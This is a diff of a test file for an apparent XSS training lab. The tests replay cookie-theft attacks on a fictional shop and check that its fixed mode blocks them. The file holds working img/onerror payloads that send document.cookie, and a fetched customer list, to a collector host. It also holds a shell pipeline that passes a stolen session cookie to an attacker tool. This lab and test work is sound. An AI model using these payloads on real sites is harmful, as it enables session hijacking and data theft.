@@ -6,7 +6,10 @@ const variant = "xss-cookie-theft";
 const base = (mode: string) => `${ORIGINS.shop}/v/${variant}/${mode}`;
 const collector = new URL(ORIGINS.collector).host;
 const COOKIE_PAYLOAD = `<img src=x onerror="new Image().src='//${collector}/c?'+document.cookie">`;
-const FETCH_PAYLOAD = `<img src=x onerror="fetch('customers').then(r=>r.text()).then(t=>navigator.sendBeacon('//${collector}/c',t.match(/[\\w.]+@nordvik\\.example/g).join(' ')))">`;
+// Naive's exfiltration: the customers' names (the local parts) in the path of one /oob/naive/ request, so
+// they show on the collector's Callbacks page in the Victim pane.
+const FETCH_PAYLOAD = `<img src=x onerror="fetch('customers').then(r=>r.text()).then(t=>navigator.sendBeacon('//${collector}/oob/naive/'+t.match(/[\\w.]+(?=@nordvik)/g).join(',')))">`;
+const CUSTOMER_LIST = /POST \/oob\/naive\/admin,erik\.lund,anna\.berg[\w.,]* from=/;
 const STOLEN = /GET \/c\?nordvik_session=([0-9a-f]{64})/;
 
 beforeEach(async () => {
@@ -95,9 +98,7 @@ test("naive: the same payload arrives empty, the fetch payload sends the custome
   await clearCollector();
   assert.equal((await post("naive", FETCH_PAYLOAD)).status, 200);
   await botReadsInbox("naive");
-  const m = await waitFor(/POST \/c (.*)$/m);
-  assert.match(m[1]!, /admin@nordvik\.example/);
-  assert.match(m[1]!, /anna\.berg@nordvik\.example/);
+  await waitFor(CUSTOMER_LIST);
 });
 
 test("fixed: the payloads show as text in the inbox and nothing reaches the collector", { timeout: 60_000 }, async () => {
@@ -111,7 +112,7 @@ test("fixed: the payloads show as text in the inbox and nothing reaches the coll
   await csp.text();
   await botReadsInbox("fixed");
   await new Promise((r) => setTimeout(r, 3000));
-  assert.doesNotMatch(await collectorLog(), /\/c/);
+  assert.doesNotMatch(await collectorLog(), /\/c|\/oob\/(vulnerable|naive|fixed)\//);
 });
 
 test("the bot's visit shows in the trace", { timeout: 60_000 }, async () => {
@@ -131,14 +132,12 @@ test("a payload that beacons for ever still lets the run finish", { timeout: 60_
 });
 
 const LESSON = "A03/xss/cookie-theft.md";
-const CUSTOMERS = "grep 'POST /c' ~/collector.log | tail -1";
 const STASH = (mode: string) => `grep -o 'nordvik_session=[0-9a-f]*' ~/collector.log | tail -1 | /opt/tools/use-cookie.py ${variant}/${mode}`;
 
 test("the lesson's fences are the ones these tests replay", async () => {
-  // No log-reading tails: the Loot page shows the requests. The stash is the attacker's tool, and the
-  // customer list is Naive's landing.
-  assert.deepEqual(await demoFences(LESSON), [STASH("vulnerable"), CUSTOMERS]);
-  assert.deepEqual(await demoFences(LESSON, "attacker-web"), [`phish/use-cookie-${variant}`]);
+  // One terminal step: the stash, the attacker's tool. The customer list lands on the Callbacks page.
+  assert.deepEqual(await demoFences(LESSON), [STASH("vulnerable")]);
+  assert.deepEqual(await demoFences(LESSON, "attacker-web"), [`phish/use-cookie-${variant}`, "loot/oob"]);
   assert.deepEqual(await demoFences(LESSON, "victim-bot"), Array(4).fill("admin-reads-support"));
 });
 
@@ -170,11 +169,11 @@ test("naive: HttpOnly leaves no cookie to hand over, and the vulnerable mode's s
   assert.equal((await getPage(`${base("naive")}/admin`, `nordvik_session=${stolen}`)).status, 303);
   assert.equal((await post("naive", FETCH_PAYLOAD)).status, 200);
   await botReadsInbox("naive");
-  await waitFor(/POST \/c admin@nordvik\.example/);
-  // The lesson's last Naive step prints that line: the shop's customer list.
-  const list = await inAttacker([CUSTOMERS]);
-  assert.equal(list.code, 0, list.stderr);
-  assert.match(list.stdout, /POST \/c admin@nordvik\.example .*anna\.berg@nordvik\.example/);
+  await waitFor(CUSTOMER_LIST);
+  // The lesson's last Naive step opens the Callbacks page: the shop's customer list, in its own row.
+  const loot = await getPage(`${ORIGINS.collector}/loot/oob/naive`);
+  assert.equal(loot.status, 200);
+  assert.match(loot.text, /<td>\/oob\/naive\/admin,erik\.lund,anna\.berg[\w.,]*<\/td>/);
 });
 
 test("fixed: the same message reaches no collector and leaves no cookie to hand over", { timeout: 90_000 }, async () => {
